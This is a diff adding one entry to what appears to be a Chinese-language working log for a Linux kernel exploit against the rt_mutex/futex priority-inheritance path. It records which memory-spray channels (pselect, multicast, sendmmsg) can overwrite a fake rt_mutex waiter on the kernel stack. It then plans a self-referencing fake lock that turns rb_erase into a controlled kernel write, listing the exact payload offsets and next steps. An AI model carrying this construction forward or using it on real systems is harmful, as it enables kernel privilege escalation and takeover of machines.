@@ -2064,3 +2064,44 @@ Call trace: task_blocks_on_rt_mutex+0x190 → __rt_mutex_start_proxy_lock → fu
    + 用 MCAST 只覆盖 pc（buf+0x80，与 family 不冲突）
    ⇒ 两个通道**组合**出完整 fake waiter（right 保持内核遗留的 0）
 ```
+
+## A171 sendmmsg 通道也不覆盖（落进来的是内核 msg_sys）；转向 **[11] pi_tree 路径**（三字全在 pselect 覆盖区）
+
+### 本轮标定（KP1580）
+```
+G12_NM_FILL=1（nm 128B 每 8B 编码 0xdead…|offset）+ NM_BASE=0x48
+x0 = 0x0000002000000080 被当 lock 解引用
+⇒ 落进来的是内核自己的 msg_hdr（namelen=0x80 | 0x20<<32），**不是我们的 address 缓冲**
+⇒ sendmmsg 这条在本机不可用作投递（至少当前的 ___sys_sendmsg 帧深不匹配）
+```
+
+### 三个通道的覆盖面（已全部摸清）
+```
+pselect   : waiter 字 2..9（left, pi.pc, pi.right, pi.left, task, lock, prio, deadline）
+MCAST(gsr): 字 0..9，但 right 与 gsr_source.ss_family 冲突（必须 AF_INET=2）⇒ right 不能为 0
+sendmmsg  : 实为 msg_sys 落地，用户缓冲未覆盖 waiter
+```
+
+### ⇒ 新路线：走 [11] 的 `rt_mutex_dequeue_pi(task, waiter)`，它用的是 **pi_tree**（三字全可控）
+```
+构造：
+  lock  = waiter + 0x10          ← 自引用假锁（waiter 地址可由 perf 算出：栈基+0x3b18）
+  则 lock+0x00 = waiter+0x10 = 字2 = left   → 设 0（trylock 成功）
+     lock+0x08 = waiter+0x18 = 字3 = pi.pc  → 可控
+     lock+0x10 = waiter+0x20 = 字4 = pi.right（同时是 rb_leftmost）→ 可控
+     lock+0x20 = waiter+0x30 = 字6 = task（同时是假锁 owner）→ 可控
+链上的效果：
+  [5] trylock(0) ✓   [6] lock≠orig、owner≠top_task ✓
+  [7] dequeue 跳过（pc=self）；enqueue 用 rb_node(pi.pc) 作 parent
+  [9] owner≠0 ⇒ 继续   [10] task = owner（我们给的指针）
+  [11] waiter == top_waiter(lock)（把 rb_leftmost 设成 waiter 地址即可成立）
+       ⇒ rt_mutex_dequeue_pi(task, waiter) ⇒ **rb_erase(&waiter->pi_tree, &task->pi_waiters)**
+       ⇒ 用 pi.pc / pi.right / pi.left 做 **值与地址双控写**
+```
+### 下一轮（实现顺序）
+```
+1) 用 perf 采样算出 waiter 绝对地址（已有：栈基+0x3b18）
+2) pselect payload：fs+0x00=0（left） fs+0x08=pi.pc(VALUE) fs+0x10=pi.right(目标/TARGET)
+   fs+0x18=pi.left(0) fs+0x20=task(真实 task 或 waiter) fs+0x40=lock(waiter+0x10)
+3) 用 G12_WALK_SCHED 驱 walk，观察 KP：若 fault 出现在 pi.pc/pi.right 期望的地址 ⇒ 双控写成立
+```
